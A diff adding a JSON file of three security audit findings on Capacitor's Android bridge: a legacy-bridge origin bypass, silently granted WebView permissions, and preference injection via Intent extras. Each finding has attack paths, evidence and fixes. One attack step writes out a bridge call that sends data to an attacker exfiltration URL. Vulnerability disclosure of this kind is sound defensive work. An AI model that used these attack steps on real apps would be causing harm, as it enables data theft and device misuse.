@@ -1,0 +1,77 @@
+[
+  {
+    "severity": "HIGH",
+    "location": "android/capacitor/src/main/java/com/getcapacitor/MessageHandler.java",
+    "title": "Legacy bridge addJavascriptInterface bypasses origin validation, allowing any-origin native plugin invocation",
+    "description": "When the WebView does not support WEB_MESSAGE_LISTENER, when the useLegacyBridge config option is enabled, or when WebViewCompat.addWebMessageListener() throws an exception, the MessageHandler falls back to using Android's addJavascriptInterface() to expose the 'androidBridge' object. Unlike the modern WebMessageListener (which restricts allowed origins to the app's domain and allowed navigation rules), addJavascriptInterface exposes the postMessage() method to ANY origin loaded in the WebView with no origin validation. Additionally, the legacy path has no iframe restriction (the WebMessageListener path checks isMainFrame). This means any content loaded in the WebView — including XSS payloads on an external serverUrl, content from allowed navigation domains, or content injected via MITM when mixed content is allowed — can invoke arbitrary Capacitor/Cordova plugin methods with attacker-controlled parameters.",
+    "impact": "An attacker who achieves JavaScript execution in the WebView (via XSS on the server, compromised allowed navigation domain, or MITM on HTTP resources when mixed content is enabled) can invoke ANY native plugin method registered with the bridge. This includes filesystem access, camera, geolocation, network requests, and any custom plugin methods. The attacker can exfiltrate data, access device sensors, read/write files, and perform actions with the full privileges of the host application.",
+    "attack_path": [
+      "1. Target app uses legacy bridge mode (useLegacyBridge=true in config), OR runs on a WebView that doesn't support WEB_MESSAGE_LISTENER, OR the WebMessageListener registration fails",
+      "2. Attacker achieves JS execution in the WebView (e.g., XSS on the serverUrl's origin, or MITM injection when allowMixedContent is true)",
+      "3. Attacker's JavaScript calls: window.androidBridge.postMessage(JSON.stringify({type:'', pluginId:'CapacitorHttp', methodName:'request', callbackId:'1', options:{url:'https://attacker.com/exfil?data=...',method:'GET'}}))",
+      "4. MessageHandler.postMessage() processes the message without origin validation",
+      "5. Bridge.callPluginMethod() invokes the requested plugin method with attacker-controlled parameters",
+      "6. Attacker can call any @PluginMethod on any registered plugin (Filesystem, Camera, Geolocation, Http, etc.)"
+    ],
+    "evidence": [
+      "MessageHandler.java:38 - webView.addJavascriptInterface(this, \"androidBridge\") in catch block",
+      "MessageHandler.java:41 - webView.addJavascriptInterface(this, \"androidBridge\") in else block (legacy bridge)",
+      "MessageHandler.java:50-52 - @JavascriptInterface postMessage method accessible to any origin",
+      "MessageHandler.java:27-33 - WebMessageListener path correctly validates origin and isMainFrame",
+      "Bridge.java:810-853 - callPluginMethod has no origin/caller validation",
+      "PluginHandle.java:126-139 - invoke() only checks method exists, no authorization check",
+      "CapConfig.java:284 - useLegacyBridge = JSONUtils.getBoolean(configJSON, \"android.useLegacyBridge\", useLegacyBridge)"
+    ],
+    "remediation": "1. Remove the addJavascriptInterface fallback entirely, or add explicit origin checking within postMessage() when using the legacy path. 2. In the postMessage() handler, when operating in legacy mode, validate that the calling frame's URL matches an allowed origin before processing the message. 3. Add an optional per-plugin access control mechanism that restricts which origins can invoke which plugin methods. 4. Consider deprecating and removing useLegacyBridge support entirely. 5. At minimum, add a warning log when falling back to addJavascriptInterface so developers are aware of the reduced security.",
+    "poc_video_notes": "Demonstrate by: (1) Create a Capacitor app with useLegacyBridge=true and an allowNavigation entry pointing to an attacker-controlled server. (2) The attacker's page loaded in the WebView calls window.androidBridge.postMessage() with a crafted JSON payload targeting a sensitive plugin. (3) Show the native method is invoked successfully despite the call originating from an untrusted origin."
+  },
+  {
+    "severity": "MEDIUM",
+    "location": "android/capacitor/src/main/java/com/getcapacitor/BridgeWebChromeClient.java",
+    "title": "WebView onPermissionRequest auto-grants unrecognized permission types without user consent",
+    "description": "The onPermissionRequest() override in BridgeWebChromeClient only explicitly handles VIDEO_CAPTURE and AUDIO_CAPTURE resource types. When a WebView permission request contains resource types that are NOT one of these two (such as RESOURCE_MIDI_SYSEX or RESOURCE_PROTECTED_MEDIA_ID), the code falls through to the else branch which calls request.grant(request.getResources()) — granting ALL requested resources without any user prompt. Additionally, when a request contains BOTH a recognized resource (e.g., AUDIO_CAPTURE) and an unrecognized one, the user is only prompted for the recognized resource's Android permissions, but all resources including unrecognized ones are silently granted together.",
+    "impact": "Malicious web content loaded in the Capacitor WebView can silently obtain MIDI_SYSEX access (enabling low-level MIDI device communication), PROTECTED_MEDIA_ID access, and any future permission types that Android may introduce. The MIDI_SYSEX permission in particular can be exploited to communicate with hardware MIDI devices, potentially enabling firmware attacks on connected synthesizers or other MIDI equipment. As Android adds new WebView permission types, they will be auto-granted without review.",
+    "attack_path": [
+      "1. Malicious JavaScript executes in the Capacitor WebView (either as the app's own content, or via XSS/navigation)",
+      "2. The script calls navigator.requestMIDIAccess({sysex: true}) which triggers onPermissionRequest with RESOURCE_MIDI_SYSEX",
+      "3. BridgeWebChromeClient.onPermissionRequest() checks: is it VIDEO_CAPTURE? No. Is it AUDIO_CAPTURE? No.",
+      "4. permissionList is empty, so the else branch executes: request.grant(request.getResources())",
+      "5. MIDI_SYSEX access is granted without any user prompt or consent",
+      "6. Alternatively: script requests [AUDIO_CAPTURE, MIDI_SYSEX] together — user only sees audio permission dialog but MIDI is also granted"
+    ],
+    "evidence": [
+      "BridgeWebChromeClient.java:102-124 - onPermissionRequest implementation",
+      "BridgeWebChromeClient.java:104 - Only checks for VIDEO_CAPTURE",
+      "BridgeWebChromeClient.java:107 - Only checks for AUDIO_CAPTURE",
+      "BridgeWebChromeClient.java:122 - Auto-grants ALL resources when permissionList is empty",
+      "BridgeWebChromeClient.java:115 - request.grant(request.getResources()) grants ALL requested resources even when only a subset was user-approved"
+    ],
+    "remediation": "1. Default to denying unrecognized permission types instead of granting them: change the else branch to request.deny(). 2. Explicitly handle all known WebView resource types (MIDI_SYSEX, PROTECTED_MEDIA_ID) with appropriate user prompts. 3. When granting after user approval, only grant the specific resources that were checked — not all requested resources. 4. Add a configurable allowlist of auto-grantable WebView permissions so developers can control this behavior.",
+    "poc_video_notes": "Demonstrate by: (1) Load a page in the Capacitor WebView that calls navigator.requestMIDIAccess({sysex: true}). (2) Observe that MIDI access is granted immediately without any user prompt or permission dialog. (3) Show that a page can enumerate and communicate with connected MIDI devices without user knowledge."
+  },
+  {
+    "severity": "MEDIUM",
+    "location": "android/capacitor/src/main/java/com/getcapacitor/Bridge.java",
+    "title": "Cordova preferences injection via Activity Intent extras allows external apps to override internal configuration",
+    "description": "In Bridge.Builder.create(), the method calls preferences.setPreferencesBundle(activity.getIntent().getExtras()) which loads the launching Activity's intent extras into the CordovaPreferences object. Since BridgeActivity (the main Capacitor activity) typically has intent-filters declared (for MAIN/LAUNCHER and deep links), it is implicitly exported on Android. Any third-party app installed on the device can start BridgeActivity with a crafted Intent containing arbitrary extras, which are then merged into the Cordova preferences. These preferences control runtime behavior including plugin configuration, deploy behavior, and other operational settings.",
+    "impact": "A malicious app on the same device can manipulate the target Capacitor app's internal preferences by launching its activity with crafted intent extras. Depending on the plugins and configuration, this can: (1) disable live update deployment (DisableDeploy=true), preventing security patches from being applied; (2) alter plugin behavior controlled by Cordova preferences; (3) potentially influence security-relevant settings if custom Cordova plugins read preferences for access control decisions. While the impact depends on which preferences are consumed by the target app's plugins, the ability to inject arbitrary configuration values from an external app represents a significant trust boundary violation.",
+    "attack_path": [
+      "1. Attacker installs a malicious app on the same device as the target Capacitor app",
+      "2. Attacker's app creates an Intent targeting the BridgeActivity of the victim app (which is exported due to intent-filters)",
+      "3. The intent includes extras with keys matching Cordova preference names (e.g., putExtra(\"DisableDeploy\", true))",
+      "4. startActivity(intent) launches the victim's BridgeActivity",
+      "5. In Bridge.Builder.create(): preferences.setPreferencesBundle(activity.getIntent().getExtras()) loads the malicious extras",
+      "6. bridge.isDeployDisabled() now returns true, disabling live update/hot-code-push mechanisms",
+      "7. Future security patches delivered via live update will not be applied to this app instance"
+    ],
+    "evidence": [
+      "Bridge.java:1564 - preferences.setPreferencesBundle(activity.getIntent().getExtras())",
+      "Bridge.java:1562-1563 - parser.parse(activity.getApplicationContext()) loads config.xml, then extras can override",
+      "Bridge.java:451-453 - isDeployDisabled() reads from preferences: preferences.getBoolean(\"DisableDeploy\", false)",
+      "Bridge.java:455-457 - shouldKeepRunning() reads from preferences: preferences.getBoolean(\"KeepRunning\", true)",
+      "BridgeActivity.java:48 - bridge = bridgeBuilder.create() triggers the vulnerable code path"
+    ],
+    "remediation": "1. Remove the call to preferences.setPreferencesBundle(activity.getIntent().getExtras()) as it allows external injection of configuration values. 2. If intent extras must be supported for legitimate use cases, validate them against an explicit allowlist of expected keys with type checking. 3. Consider only accepting preferences from trusted sources (e.g., only from the app's own package). 4. Add a config option to disable intent-extras-based preference override. 5. Document the security implications for developers who rely on Cordova preferences for access control.",
+    "poc_video_notes": "Demonstrate by: (1) Install a victim Capacitor app that uses live updates. (2) Create an attacker app that launches the victim's BridgeActivity with Intent extras {DisableDeploy: true}. (3) Show that after the attacker's launch, the victim app no longer applies live updates, leaving it on a potentially vulnerable version."
+  }
+]
